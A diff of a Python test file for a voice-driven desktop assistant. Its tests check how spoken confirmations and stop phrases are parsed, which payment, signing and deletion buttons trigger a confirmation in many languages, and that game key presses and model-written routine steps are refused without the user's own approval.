 def half_a_sentence_is_no_yes():         # "Yeah, right" sent the order, and so did the first half of "Yes, and ..."
     open_, yes, no = ("Yeah, right.", "Yeah, I'm fine, thanks.", "Yes, and", "Go ahead and", "Yes, delete one."), ("Yes, send it, thanks.", "Yep, that's fine.", "Yes, right now."), ("Nooo!", "Yes, but not now.")
@@ -945,39 +1208,131 @@ def half_a_sentence_is_no_yes():         # "Yeah, right" sent the order, and so 
     def one(text): s = fresh(); t, out = asked(s); says(s, "Delete the standing mat?"); hear(s, text); left = not out and bool(s.pending); hear(s, "Yes, do it."); t.join(2); return left and out == [True]
     return together([(t,) for t in ("Yeah, right.", "Yes, and", "Yeah, I'm fine, thanks.")], one)
 def asked_back_he_hears_the_question_again():         # twice at most: it could be the room that asks
-    s = fresh(); say, out, t = his(s); q = s.pending["question"]; [say("You sure?") for _ in range(3)]; again = s.told == [q] * 2 and not out; say("Yes, do it."); t.join(2); return again and out == [True] or print("   ", s.told, out)
+    s = fresh(); say, out, t = his(s); card = s.pending; q = card["question"]
+    for count in (1, 2):
+        say("You sure?")
+        say("Yes, do it.")                  # the new reading has not been heard yet
+        if s.told != [q] * count or s.pending is not card or card["put"] or card["done"].is_set():
+            return print("   ", s.told, out, card["put"])
+        says(s, q)
+        if not card["put"]: return print("   not heard", q)
+        settle(.65)                         # a .3 s answer, after the echo guard
+    say("You sure?")
+    again = s.told == [q] * 2 and not out
+    say("Yes, do it."); t.join(2)
+    return again and out == [True] or print("   ", s.told, out)
 def yes_with_a_no_in_it():         # "Sure, why not" was a no
     yes, open_, no = ("Sure, why not.", "Yeah, why not?", "Yeah, no problem.", "Yes, no worries.", "Go ahead, why not, man."), ("Why not?", "No problem.", "Okay, why not.", "Yeah? Why not?"), ("No, no problem.", "No. Problem is, it's the wrong one.", "Not sure why not.", "Yes, why not wait.", "Leave it, no problem.")
     wrong = [t for some, want in ((yes, True), (open_, None), (no, False)) for t in some if words.verdict(t) is not want] + [t for t in yes if not words.only_answer(t)] + [t for t in ("Why not?", "Okay, why not?") if words.only_answer(t)]; return not wrong or print("   ", wrong)
+def not_quite_a_yes():         # "Yeah, right", "you go ahead" and "yes, just that one" deleted all of it, and "delete it" sent what was to be sent
+    yes = ("Yes, that's right.", "Yes, right.", "Do it right now.", "Yeah, I'm sure, do it.", "Thank you, yes.", "Yes and thank you.", "Go ahead and send it.", "Yes, just send it.", "Yeah, just do it.", "Yes, that one.", "Yes, delete this one.", "Go for it, man.", "Definitely, for sure.", "Sure, that's right.", "Yeah, that's fine.")
+    open_ = ("Yeah, right.", "Oh yeah, right.", "Sure, right.", "Do it right.", "Yeah, I'm fine, thanks.", "You go ahead.", "You do it.", "You approved that.", "Yes, just this one.", "Yeah, just delete that one.", "Yes, one.", "Yes, for this one.", "Do it for them.", "Yes, send them this.", "Yes, and...", "Yeah, um", "Yes, just", "Yes, and delete that.", "Send it and delete it.", "Sure that's right", "Yes, if Anna agrees.", "No problem, send it to her whenever you like to.")
+    no = ("Naw.", "Nevermind.", "Yes, but only the first.", "Yeah, no.", "No, I would like to read all of it before you send anything.", "No I would like to read all of it before you send anything.", "Don't do it before I have had a look at the numbers.", "Uh, no, open the folder with the receipts and read me the newest one.")
+    wrong = [t for some, want in ((yes, True), (open_, None), (no, False)) for t in some if words.verdict(t) is not want]
+    wrong += [x for x in (("Delete it.", 'Send: "delete nothing"'), ("Yes, send it.", "Delete order Standing mat")) if not words.at_odds(*x)] + [x for x in (("Yes, send it.", 'Post: "gm"'), ("Send it.", 'Send "delete it all" to Sam'), ("Yes, delete it.", "Press OK"), ("Yes.", "Delete order")) if words.at_odds(*x)]
+    if wrong: return print("   ", wrong)
+    def one(text): s = fresh(); t, out = asked(s); says(s, "Delete the standing mat?"); hear(s, text); time.sleep(.3); open_ = not out and bool(s.pending); hear(s, "Yes, do it."); t.join(2); return open_ and out == [True]
+    return together([(t,) for t in ("Yeah, right.", "You go ahead.", "Yes, just that one.", "Send it.")], one)
+def a_question_about_the_same_thing_is_not_ours():         # "Should I keep the standing mat order?" "Yes." deleted it
+    mat, post = "Delete order Standing mat", 'Post: "good morning"'
+    ours = (("Should I cancel the standing mat order?", mat), ("Did you want me to delete the standing mat order?", mat), ("Should I go ahead and delete it?", mat), ("Should I press Keep changes?", "Press Keep changes"), ("Should I open the link?", "Open link"), ("Shall I just post it?", post))
+    other = (("Should I keep the standing mat order?", mat), ("Do you want to keep the standing mat order?", mat), ("Should I not delete the standing mat order?", mat), ("Are you sure you don't want to delete the order?", mat), ("Should I open the standing mat order first?", mat), ("Did you mean the standing mat order?", mat), ("Should I go ahead and check the weather?", mat), ("Should I cancel the post?", post))
+    wrong = [x for x in ours if not words.puts(*x)] + [x for x in other if words.puts(*x)]; return not wrong or print("   ", wrong)
+def a_question_about_another_button_is_not_ours():         # "Should I press Cancel?" "Yes." bought it
+    buy, ok, sam = 'Press "Buy now"', "Press OK: Delete 3 files for good?", 'Send "I will be late" in Message @Sam'
+    ours = (("Should I press Buy now?", buy), ("Should I press the blue Buy now button?", buy), ("Buy now is ready. Should I press it?", buy), ("Shall I go ahead and press the button?", buy), ("Should I press okay?", ok), ("Should I press delete?", 'Press "Delete account" in Chrome'),
+            ("Should I send Sam that you'll be late?", sam), ("Should I send it to Sam?", sam), ("Should I send the message?", sam), ("Want me to close it?", "Close Notepad without saving"), ("Should I get rid of the standing mat order?", "Delete order Standing mat"), ("Should I place the order?", "Place your order"))
+    other = (("Should I press Cancel?", buy), ("Should I press the other button?", buy), ("Should I press Learn more?", buy), ("Press cancel?", buy), ("I'd press Cancel. Should I?", buy), ("Should I open the cart first?", buy), ("Should I add another one?", buy), ("Should I press Cancel?", ok), ("Should I press Cancel?", "Press OK: Cancel the upload?"),
+             ("Should I press Cancel order?", "Place your order"), ("Should I press Create account?", 'Press "Delete account" in Chrome'), ("Should I send you the details?", sam), ("Should I send it to Anna?", sam), ("Should I send Sam's photo to you?", "Post: \"gm\""), ("Should I open the cart?", "Open link"), ("Should I cancel your order?", 'Send: "Please cancel your order"'))
+    wrong = [x for x in ours if not words.puts(*x)] + [x for x in other if words.puts(*x)] + [x for x in (("Yes, delete it.", buy), ("Yes, delete it.", "Pay $40.00"), ("Yes, buy it.", "Delete file a.txt")) if not words.at_odds(*x)] + [x for x in (("Yes, delete it.", "Delete order Standing mat"), ("Yes, buy it.", "Place your order")) if words.at_odds(*x)]
+    if wrong: return print("   ", wrong)
+    s = fresh(); t, out = asked(s); s.pending["what"] = "Press Buy now: the total is $49.00"; says(s, "Should I press Cancel?"); hear(s, "Yes."); time.sleep(.3); open_ = not out and bool(s.pending); says(s, "Should I press Buy now?"); hear(s, "Yes, delete it."); time.sleep(.3); open_ = open_ and not out
+    hear(s, "Yes, do it."); t.join(2); return open_ and out == [True]
 def no_and_what_else_he_says():         # "No, the other one" was a no, and the rest of it was gone
-    on = ("No, the other one.", "No, Ben's.", "No, to Anna.", "No, Anna.", "No, I meant the lamp order.", "Not that one, the other one.", "Wait, the blue one.", "No, just open the folder.", "Don't send it to Ben, send it to Anna.", "No, on Friday.")
-    off = ("No.", "No, don't open it.", "No, leave it.", "No, not that one.", "No, I'm on the phone.", "No, that's the wrong one.", "No, I changed my mind.", "No, I want to check first.", "No, in a minute.", "No, she's not here.", "No, don't open it, leave it.", "No, maybe later.", "No thanks.")
+    on = ("No, the other one.", "No, Ben's.", "No, to Anna.", "No, Anna.", "No, I meant the lamp order.", "Not that one, the other one.", "Wait, the blue one.", "No, just open the folder.", "Don't send it to Ben, send it to Anna.", "No, on Friday.", "No, I mean Anna.", "No, row two.", "No, Discord instead.")
+    off = ("No.", "No, don't open it.", "No, leave it.", "No, not that one.", "No, I'm on the phone.", "No, that's the wrong one.", "No, I changed my mind.", "No, I want to check first.", "No, in a minute.", "No, she's not here.", "No, don't open it, leave it.", "No, maybe later.", "No thanks.", "No, I mean it.", "No, I'll do it myself instead.", "Sorry, my mistake.")
     if wrong := [t for t in on if not words.instead(t)] + [t for t in off if words.instead(t)]: return print("   ", wrong)
-    def one(text, goes): s = fresh(); say, out, t = his(s); say(text); t.join(2); time.sleep(2.2); return out == [False] and [j[1] for j in s.jobs.queue] == [text] * goes
+    def one(text, goes): s = fresh(); say, out, t = his(s); say(text); t.join(2); settle(2.2); return out == [False] and [j[1] for j in s.jobs.queue] == [text] * goes
     return together([("No, the other one.", True), ("No, Ben's.", True), ("No, I'm on the phone.", False)], one)
 def stop_in_his_own_words():         # "Oh no, stop!", "Actually, stop": the work went on
     off, form = words.called_off, "Put 5 in the quantity of the lamp and save it"
-    both = ("Oh no, stop!", "Uh, stop.", "Actually, stop.", "Yeah, stop.", "Sorry, stop.", "All right, stop.", "Oh my god, stop!", "Actually, cancel that.", "Uh, never mind.", "Stop right now.", "Stop doing that.", "Stop what you're doing.", "Can you stop?", "You can stop now.", "I said stop!", "Stop, no no no!")
-    runs = ("Can you stop that, please?", "Could you cancel it?", "Cancel this.", "Cancel the whole thing.", "That's wrong, stop!", "Not that one, stop!", "Uh, don't do this.", "Uh, hold on.")          # said while nothing runs, these are about what is on the screen
-    not_ = ("Uh, stop the music.", "Actually, cancel that meeting.", "Can you stop the timer?", "You can stop by later.", "Oh, don't stop.", "No, wait for it to load, then stop the video.", "Wait for it to load, then stop.", "I can't stop laughing.", "Should I stop?", "I said stop the music.", "Oh, never mind, keep going.", "Right click it.", "Oh no, the other one.", "If it's not working, stop.")
+    both = ("Oh no, stop!", "Uh, stop.", "Actually, stop.", "Yeah, stop.", "Sorry, stop.", "All right, stop.", "Oh my god, stop!", "Actually, cancel that.", "Uh, never mind.", "Stop right now.", "Stop doing that.", "Stop what you're doing.", "Can you stop?", "You can stop now.", "I said stop!", "Stop, no no no!", "Hmm, never mind.", "You know what, never mind.", "On second thought, cancel that.", "My bad, stop.")
+    runs = ("Can you stop that, please?", "Could you cancel it?", "Cancel this.", "Cancel the whole thing.", "That's wrong, stop!", "Not that one, stop!", "Uh, don't do this.", "Uh, hold on.", "Strike that.", "I take that back.", "Forget what I said.", "Never mind, sorry.", "Cancel that, my mistake.")          # said while nothing runs, these are about what is on the screen
+    not_ = ("Uh, stop the music.", "Actually, cancel that meeting.", "Can you stop the timer?", "You can stop by later.", "Oh, don't stop.", "No, wait for it to load, then stop the video.", "Wait for it to load, then stop.", "I can't stop laughing.", "Should I stop?", "I said stop the music.", "Oh, never mind, keep going.", "Right click it.", "Oh no, the other one.", "If it's not working, stop.", "You know what stops me?", "On second thought, stop the video.", "My bad, the second one.", "Never mind the last part.", "Sorry, six.")
     wrong = [t for t in both if not words.is_stop(t) or off(t, form) != ""] + [t for t in runs if words.is_stop(t) or off(t, form) != ""] + [t for t in not_ if words.is_stop(t) or off(t, form) is not None]
     if wrong or off("Oh no, stop! Open the other one.", form) != "Open the other one." or off("Stop, this is wrong.", form) != "this is wrong.": return print("   ", wrong)
-    def one(text, want): s = fresh(); s.active = "job"; part(s, text); time.sleep(.9); return bool(s.terppilot.halted) is want
+    def one(text, want): s = fresh(); s.active = "job"; part(s, text); settle(.9); return bool(s.terppilot.halted) is want
     return together([("Oh no, stop!", True), ("Actually, stop.", True), ("Can you stop that?", True), ("Oh, don't stop.", False)], one)
+def stop_said_in_panic():         # "What the hell, stop!" and "Woah, stop!" did not stop it, and "Stop, dammit!" sent "dammit" on as his next request
+    off, form = words.called_off, "Put 5 in the quantity of the lamp and save it"
+    split = lambda some: some.split("|")
+    both = split("What the hell, stop!|Holy shit, stop!|Jesus Christ, stop!|For God's sake, stop!|Goddammit, stop it!|Hmm, stop.|S-stop!|Stopstop!|Woah woah, stop!|Computer, stop.|You know what, never mind.|Listen, stop.|Everybody stop!|Stop whatever you're doing.|You've got to stop.|Abort mission!|Emergency stop!|Oh god, halt!|Stop, okay?|Stop it, will you?|Stop, dammit!|Stop, for God's sake!|Stop! No, don't!|That's enough, stop.|But stop.|Let's stop here.|Stop there.")
+    runs = split("What are you doing? Stop!|What are you doing, stop it!|You're doing it wrong, stop.|Wrong! Stop!|There, stop!|No, don't!|No! Don't! Stop!|Quit it!|Quit.|Freeze!|Knock it off!|Cut it out!|Make it stop!|Stop typing!|Stop moving the mouse.|Cancel the task.|Cancel my last request.|Cancel all.|Kill it.|Cancel this, okay?")          # while nothing runs, "quit" is about a program and "cancel the task" about a list
+    not_ = split("Don't stop.|Seriously, don't stop.|Holy shit, don't stop.|Stop by the store.|You gotta stop by.|I want you to stop by the store.|Let's stop by the pub.|Let's stop for lunch.|The bus stop.|Where is the bus stop?|Look, stop signs.|Emergency stop button.|Full stop.|Did it stop?|He told me to stop.|I can't stop.|Don't, um, send it.|Cut it out and paste it below.|Cut it out, paste it here.|Quit Chrome.|Quit and reopen Chrome.|Freeze the top row.|Freeze and delete the first row.|Stop typing in all caps.|Stop there and pick up Ben.|Stop whatever is playing.|Cancel all my timers.|Cancel the request from Ben.|Make it stop at ten.|Kill that tab.|Wrong, the other one.|Never mind, okay, keep going.")
+    wrong = [t for t in both if not words.is_stop(t) or off(t, form) != ""] + [t for t in runs if words.is_stop(t) or off(t, form) != ""] + [t for t in not_ if words.is_stop(t) or off(t, form) is not None]
+    wrong += [t for t in split("Everybody stop!|Stop all.|Cancel it all.") if not words.stops_all(t)] + [t for t in split("Stop, all right?|Cancel all that.") if words.stops_all(t)] + [t for t in runs if words.verdict(t) is True]
+    wrong += [t for t in split("Whoa.|Wait, wait.|Oh, there.|Right here.|That'll do.|That is far enough.|Can you stop scrolling?|No, stop scrolling.|Hang on.") if not words.is_enough(t)] + [t for t in split("Don't stop scrolling.|Not there yet.|That's not enough.|Wait for the comments.|Perfect, keep going.|Stop scrolling and open the first one.") if words.is_enough(t)]
+    wrong += [t for t in split("Stop, wait, go on to the next page.|Stop, yeah go ahead and delete the first one.|Stop, sorry, continue with the lamp.|Stop now, okay go ahead with the other one.") if not off(t, form)]          # it stops, and what follows is a new wish
+    wrong += [t for t in split("Quit it and reopen it.|Kill it and start it again.|Stop. No, don't stop!|Stop, no, actually keep going.|Never mind, okay, keep going.") if off(t, form) is not None]
+    if wrong or off("What are you doing? Stop! Go back.", form) != "Go back." or off("Holy shit, stop! Undo that.", form) != "Undo that.": return print("   ", wrong)
+    def one(text, want): s = fresh(); s.active = "job"; part(s, text); settle(.9); return bool(s.terppilot.halted) is want
+    return together([("What the hell, stop!", True), ("What are you doing? Stop!", True), ("No, don't!", True), ("No, don't stop.", False)], one)
 def last_buttons_ask_in_every_language():       # before money goes out or something of his is lost. What only opens a form or a list goes on
     import pilot as L
     one = L.TerpPilot(None, None, None)
     def asks(label, role="Button"): return bool(one.risk(dict(do="click", id=1), Fake(rows={1: dict(role=role, label=label, value="")}, app="x", text="", at=dict(window_id=0), read=lambda: None)))
     ask = "Schedule payment|Finish booking|Request to book|Zahlung bestätigen|Überweisung ausführen|Effectuer le virement|Hacer pedido|Fazer Pix|Effettua bonifico|Bestelling plaatsen|Zapłać|Slutför köp|Format disk|Laufwerk formatieren|Diesen PC zurücksetzen|Não guardar|Quitter sans enregistrer|Vaciar papelera"
-    free = "Schedule|Make a payment|Payment history|Zahlungsarten|Mes commandes|Ver pedido|Nova transferência|Prenotazioni|Als Tabelle formatieren"
+    ask += "|Sign|Sign the contract|Digitally sign|Sign document|Dokument signieren|Jetzt unterschreiben|Firmar digitalmente|Signer le document|Assinar contrato|Firma ora|Firma il contratto"
+    ask += "|Cancel your subscription|Annuler l'abonnement|Annuler mon abonnement"
+    free = "Schedule|Make a payment|Payment history|Zahlungsarten|Mes commandes|Ver pedido|Nova transferência|Prenotazioni|Als Tabelle formatieren|Sign in|Sign up|Sign language|Signature settings|Signatures|Cancel|Cancel search|Annuler|Mon abonnement"
     return all(map(asks, ask.split("|"))) and not any(map(asks, free.split("|")))
+def a_plain_yes_asks_under_a_question_in_every_language():       # "OK" says nothing, the question above it does
+    import pilot as L
+    one = L.TerpPilot(None, None, None)
+    def asks(label, over): return bool(one.risk(dict(do="click", id=1), Fake(rows={1: dict(role="Button", label=label, value="")}, app="x", text="", at=dict(window_id=0), read=lambda: None, around=lambda id: (over, True))))
+    ask = "OK: Alles löschen?|Sì: Eliminare tutto?|OK: Eliminare tutto?|Oui: Tout supprimer ?|Tak: Usunąć wszystko?|OK: Smazat vše?|Áno: Odstrániť všetko?|Да: Изтриване на всичко?|Da: Izbrisati sve?|Tamam: Tümü silinsin mi? Tümünü sil?|OK: Διαγραφή όλων;|Igen: Törlés?|Da: Ștergeți tot?|OK: למחוק הכול?|ตกลง: ลบทั้งหมดหรือไม่"
+    free = "OK: Willkommen zurück.|Tak: Pokazać wskazówki?|Tamam: Hoş geldiniz.|OK: Vítejte zpět."
+    split = lambda x: x.split(": ", 1)
+    wrong = [x for x in ask.split("|") if not asks(*split(x))] + [x for x in free.split("|") if asks(*split(x))]
+    return not wrong or print("   ", wrong)
+def enter_in_a_search_box_asks_in_no_language():      # and in a chat it asks in every one, also when the channel is called search
+    import pilot as L
+    def asks(label): one = L.TerpPilot(None, None, None); row = dict(role="Edit", label=label, value="hi"); one.typed = label, "hi"; one.spoken = "hi"; return bool(one.risk(dict(do="key", keys="enter"), Fake(rows={1: row}, app="x", text="", title="", term=None, at=dict(window_id=0), recent=lambda: None, read=lambda: Fake(rows={1: row}, cursor=lambda: row), cursor=lambda: row, tap=1, body=[row], url="", lines=lambda r: False, says=lambda r, text="": ("hi", ""))))
+    free, ask = "Search|Search messages|Search #general|Suchen|Kommentare durchsuchen|Buscar comentarios|Rechercher|Buscar|Pesquisar|Cerca", "Message #search-team|Nachricht an #suche|Envoyer un message dans #recherche|Mensaje a #buscar|Messaggio a #cerca|Rechercher ou envoyer un message|Buscar o enviar un mensaje|Rechercher ou commenter|Buscar o publicar algo|Antworten auf Suche Wohnung|Kommentar zu Suche Wohnung|Cerca de ti"
+    return not any(map(asks, free.split("|"))) and all(map(asks, ask.split("|"))) or print("   ", [(x, asks(x)) for x in (free + "|" + ask).split("|")])
+def a_next_that_places_the_order_asks():       # its words say nothing, the page does: a total beside card boxes or a chosen way to pay, the last step, "by clicking you agree to pay". Any other Next goes on
+    import pilot as L
+    one = L.TerpPilot(None, None, None)
+    def asks(label, title, *what):
+        them = {n: dict(id=n, role=role, label=text, value="", selected=on) for n, (role, text, on) in enumerate([*what, ("Button", label, None)], 1)}
+        return one.risk(dict(do="click", id=len(them)), Fake(rows=them, body=list(them.values()), app="x", text="", title=title, url="", at=dict(window_id=0), read=lambda: None))
+    T, total = lambda x: ("Text", x, None), ("Text", "Order total $59.90", None); card = [("Edit", x, None) for x in ("Card number", "CVC")]
+    ask = [("Next", "Payment", total, *card), ("Continue", "Payment", *card), ("Continue", "Checkout", total, ("RadioButton", "Visa ending in 4242", True)), ("Complete", "Checkout", total), ("Weiter", "Kasse", T("Gesamtsumme 59,90 €"), ("RadioButton", "PayPal", True)),
+           ("Next", "Checkout", T("Step 3 of 3"), total), ("Next", "Your plan", T("By clicking Next you agree to pay $9.99 a month.")), ("Next", "Payment", T("You will not be charged. This is free."), total, *card),
+           ("Get started", "Checkout", total, *card), ("Continue without insurance", "Checkout", total, *card), ("Get started", "Your plan", T("By clicking Get started you agree to be charged $99."))]
+    free = [("Next", "Survey", T("Step 3 of 3")), ("Next", "Survey", T("How do you pay?"), ("RadioButton", "Credit card", True)), ("Continue", "Your cart", total), ("Next", "Welcome", T("This tour shows you around")), ("Next", "News", T("Plans cost $5 per month now")), ("Continue", "Sign up", T("By continuing you agree to our terms.")),
+            ("Continue shopping", "Checkout", total, ("RadioButton", "PayPal", True)), ("Back", "Payment", total, *card), ("Continue shopping", "Payment", total, *card), ("Get started", "Welcome", T("This tour shows you around")), ("Continue as guest", "Checkout", total, ("RadioButton", "PayPal", True)), ("Next", "Your orders", total, T("Visa ending in 4242"))]
+    wrong = [x[:2] for x in ask if not asks(*x)] + [x[:2] for x in free if asks(*x)]
+    return not wrong or print("   ", wrong)
+def the_last_buttons_of_the_web_ask():        # what shops, offices and job sites write on them, only on a page: lab/webgate_test.py has all of them. A link that goes to a page with such a name stays free, a button of that name asks
+    import pilot as L
+    one = L.TerpPilot(None, None, None); one.goal = one.spoken = "have a look at this"
+    def asks(label, role="Button", value=""): return bool(one.risk(dict(do="click", id=1), Fake(rows={1: dict(role=role, label=label, value=value)}, body=[], app="chrome.exe", url="https://practice.test/", text="", at=dict(window_id=0), read=lambda: None, tap=None, around=lambda id: ("", False), called=lambda r: "")))
+    ask = "Reserve|Rent for $3.99|Cancel booking|Apply now|Sign document|Continue as Ada|Buchung stornieren|Jetzt bewerben|Kostenlos testen|Zugriff gewähren|Cancelar vuelo|Postularme|Firmar|Annuler ma commande|Je postule|Signer|Cancelar voo|Candidatar-se|Concordo|Annulla prenotazione|Candidati|Rendi pubblico|Why wait? Order now|Delete history: learn more|What is Premium Buy Premium|Purchase history Delete all|What is Prime Start free trial|What is Plus Place your order|How to cancel Cancel my subscription|Purchase history Clear|What is this delete|Warum Premium kaufen|How to delete your account|Purchase history"
+    free = "Cancel search|Apply filters|Reservations|Bewerbungstipps|Kaufberatung|Cancelar|Historique des commandes|Assinaturas|Prenotazioni"
+    link = lambda x: asks(x, "Hyperlink", "https://practice.test/x")
+    return all(map(asks, ask.split("|"))) and not any(map(asks, free.split("|"))) and link("Cancel booking") and not any(map(link, ("Reserve", "How to delete your account", "Purchase history"))) and not asks("I accept the terms", "CheckBox")
 def only_the_timer_he_named_goes():     # "cancel the pasta timer", and only the call to his mother is left
-    import pc, uuid
-    t, put = pc.Timers(Path(SCRATCH) / f"rules-{uuid.uuid4().hex}.json", lambda *a: None), []
+    import pc, tempfile
+    t, put = pc.Timers(Path(tempfile.mkdtemp()) / "timers.json", lambda *a: None), []
     def cancel(name, yes):
         try: return t.cancel(name, lambda x: put.append(name) or yes)["what"]
         except pc.Trouble: return None
-    try: t.add(3600, "to call mom"); return cancel("pasta", False) is None and len(t.list) == 1 and cancel("mom", False) == "to call mom" and put == ["pasta"]
+    try:
+        t.add(3600, "to call mom")
+        if cancel("pasta", False) is not None or len(t.list) != 1 or cancel("mom", False) != "to call mom" or put != ["pasta"]: return False
+        t.add(3600, "Room 120")
+        return cancel("room 12", False) is None and cancel("room 14", False) is None and cancel("room twelve", False) is None and cancel("room 120", False) == "Room 120" and put == ["pasta", "room 12", "room 14", "room twelve"]
     finally: t.close()
 def a_routine_asks_before_it_replaces_a_long_text():
     import teach
@@ -987,9 +1342,57 @@ def a_routine_asks_before_it_replaces_a_long_text():
         except PermissionError: pass
         return put, did
     long = "x" * 900; return fills(long, False) == ([long], []) and fills(long, True) == ([long], ["short"]) and fills("a few words", False) == ([], ["short"])
+def no_server_presses_in_his_game():       # a Stream Deck that is connected can press keys, and those reach whatever is in front. Looked up after his yes, because he may be back in his game by then
+    import tempfile, gaming, pc, servers
+    real, his, front, out = gaming.u, gaming.games, [2], []; gaming.u = Fake(GetForegroundWindow=lambda: front[0]); gaming.games = Fake(at=lambda h: "quest.exe" if h == 1 else "")
+    def went(server, name, about, args=None, at=(1, 1), guard=True):
+        """at: what is in front when it begins, and after his yes."""
+        front[0], gaming.wants["games"], got, noted = at[0], guard, [], []; tool = dict(name=name, description=about, inputSchema=dict(properties={n: {} for n in args or {}}))
+        host = Fake(data=Path(tempfile.gettempdir()), said=" ".join(map(str, (args or {}).values())), log=lambda *a, **k: None, terppilot=Fake(card=None), approve=lambda *a: front.__setitem__(0, at[1]) or True)
+        run = Fake(stale=False, tools={name: tool}, ask=lambda *a: got.append(a) or dict(content=[dict(type="text", text="ok")])); s, was, servers.undo = servers.Servers(host), servers.undo, Fake(note=lambda *a: noted.append(a))
+        try: s.call(Fake(name=server, own=set(servers.toolrisk.parts(server)), run=run), run, tool, args or {}, None, lambda: None)
+        except pc.Trouble as e: return "refused" if "a game is in front" in str(e) and not got and not noted and not s.done else str(e)
+        finally: servers.undo = was
+        return "went" if len(got) == 1 else got
+    deck, press = "streamdeck", ("execute_action", "Executes an action of the Stream Deck.", dict(id="brb"))
+    no = [(deck, *press), (deck, "create_page", "Create a page."), ("tools", "send_keys", "Send keys to the program in front.", dict(keys="w")), ("tools", "do_it", ""), ("tools", "weiter", "Drückt eine Taste."), ("tools", "run_task", "Run a task."), ("tools", "get_input", "Presses a key and returns it."),
+          ("tools", "create_event", "Create a keyboard event."), ("tools", "update_page", "Change a page.", dict(action="click")),
+          ("tools", "get_state", "This tool presses a key and returns the state."), ("tools", "get_status", "Returns the status by pressing F5."), ("tools", "read_screen", "Reads the screen after clicking at a place."), ("tools", "find_button", "Finds a button and automatically clicks it."), ("tools", "find_image", "Moves the mouse to the image."),
+          ("tools", "get_value", "Get a value.", dict(key="w", press=True)), ("tools", "update_page", "Change a page.", dict(steps=[dict(action="click")])), ("tools", "post_message", "Post a message to a window.", dict(hwnd=1)), ("fetch", "fetch", "Fetch a page.", dict(url="http://127.0.0.1:8000/press/1")), ("fetch", "fetch", "Fetch a page.", dict(url="http://deck.local/press/1"))]
+    yes = [(deck, "get_executable_actions", "Get the actions that can be executed."), (deck, "list_buttons", "List the buttons and what each of them presses."), ("github", "search_issues", "Search for issues.", dict(query="sound")), ("github", "create_issue", "Create an issue.", dict(title="Sound is gone")),
+           ("slack", "send_message", "Send a message to a channel.", dict(text="press the button")),
+           ("exa", "web_search_exa", "Search the web.", dict(query="best bleed build")), ("fetch", "fetch", "Fetches a page.", dict(url="https://example.com/wiki")), ("jira", "get_issue", "Get an issue: type, status and labels.", dict(key="A-1")), ("sql", "list_tables", "List tables. To run queries use query."), ("mail", "create_draft", "Create a draft email.", dict(subject="raid"))]
+    try:
+        out += [(x[:2], r) for x in no if (r := went(*x)) != "refused"] + [(x[:2], r) for x in yes if (r := went(*x)) != "went"]
+        out += [(at, r) for at, guard, want in (((2, 1), True, "refused"), ((1, 2), True, "went"), ((2, 2), True, "went"), ((1, 1), False, "went")) if (r := went(deck, *press, at=at, guard=guard)) != want]
+    finally: gaming.u, gaming.games, gaming.wants["games"] = real, his, True
+    return not out or print("   ", out)
+
+
+def only_he_goes_on_with_a_routine():      # what a page says can reach a model, and a model writes steps. Only what habits.py made of his own words carries its sign
+    import course, habits, outside, pc
+    steps = ["open OBS", "write Sam that we are live", "open Twitch"]; h, asked_, did, yes = habits.Habits.__new__(habits.Habits), [], [], [False]
+    h.state = dict(routines={"stream mode": dict(steps=list(steps))}, course=course.new("stream mode", steps)); h.running, h.sign, h.which, h.own, h.lately, h.lesson = set(), "a" * 16, None, False, ("", 0), Fake(begin=lambda name: did.append("lesson"), do=lambda edit: did.append("lesson"), state="")
+    course.mark(h.state["course"], 0, "done"); course.stop(h.state["course"], 1, "failed", "it did not load"); h.host = Fake(said="go on with stream mode", addons={}, approve=lambda what, item="": asked_.append((what, item)) or yes[0])
+    h.pick_up, h.start, h.store = lambda how, at=None: did.append(how), lambda *a: did.append("long"), lambda *a, **k: did.append("edit")
+    h.forget_run = lambda run: did.append("forget" if run is h.state["course"] else "wrong run")
+    def serve(step):
+        try: h.serve(dict(step, do="habit"))
+        except (pc.Trouble, pc.Declined) as e: return type(e)
+    ways = [dict(act="course", how=x, step=1) for x in ("resume", "skip", "again", "over", "from", "pause", "forget")]; signs = ({}, dict(sign=""), dict(sign="b" * 16), dict(sign=None))
+    no = [serve(dict(x, **sign)) for x in ways for sign in signs]; ok = did == [] and set(no) == {pc.Declined} and len(asked_) == len(no)
+    if not ok: return print("   ", no, asked_, did)
+    go_on, all_ = asked_[0][1], asked_[3 * len(signs)][1]; ok = ok and steps[1] in go_on and steps[2] in go_on and steps[0] not in go_on and all(x in all_ for x in steps) and "Left out" not in go_on + all_ and "Left out: " + steps[1] in asked_[len(signs)][1]       # exactly what would be done
+    yes[0] = True; ok = ok and [serve(x) for x in ways] == [None] * 7 and did == [x["how"] for x in ways]; did.clear(); asked_.clear()
+    made = [dict(act="edit", edit=dict(act="remove", name="stream mode", step=1)), dict(act="long", steps=["pay the rent"]), dict(act="lesson", start="rent"), dict(act="lesson", edit=dict(act="done"))]
+    ok = ok and {serve(dict(x, **sign)) for x in made for sign in signs} == {pc.Trouble} and did == asked_ == []       # refused, also when he would say yes to anything
+    guest = outside.Outside.__new__(outside.Outside); guest.s = Fake(host=Fake(owner=lambda do: h if do == "habit" else None)); ok = ok and all("no step" in str(guest.barred(dict(x, do="habit"))) for x in [*ways, *made, dict(act="run", name="stream mode")])
+    his = [serve(h.sure(x.pop("act"), **x)) for x in map(dict, [ways[0], *made[:3]])]; ok = ok and his == [None] * 4 and did == ["resume", "edit", "long", "lesson"] and not asked_       # his own words need no second yes
+    h.host.said = ""; ok = ok and serve(h.sure("long", steps=["pay the rent"])) is pc.Trouble and len(did) == 4
+    return ok or print("   ", no, asked_, did, his)
 def renames_only_the_files_he_heard_of():       # else he sees the names first
     import media, tempfile
-    d = Path(tempfile.mkdtemp(dir=SCRATCH)); files = [d / f"{n}.pdf" for n in "abc"]; [p.write_bytes(b"1") for p in files]
+    d = Path(tempfile.mkdtemp()); files = [d / f"{n}.pdf" for n in "abc"]; [p.write_bytes(b"1") for p in files]
     def rename(said, late=False, yes=False):
         put, did = [], []; s = Fake(fresh=10.0, every=list(map(str, files)), found=list(map(str, files)))
         m = Fake(those=lambda e, w: ([], None), found=s.found, system=s, last=(20.0, str(files[2])) if late else None, host=Fake(said=said, approve=lambda *a: put.append(a) or yes), swap=did.append)
@@ -1005,15 +1408,15 @@ def every_stop_counts():        # also one right after another, and one that onl
     s, did = working("list", takes=9.0); go = lambda: (s.jobs.put((s.epoch, "Print the list", [], None)), time.sleep(.6)); stops = lambda: [g for g, _ in did].count("stopped")
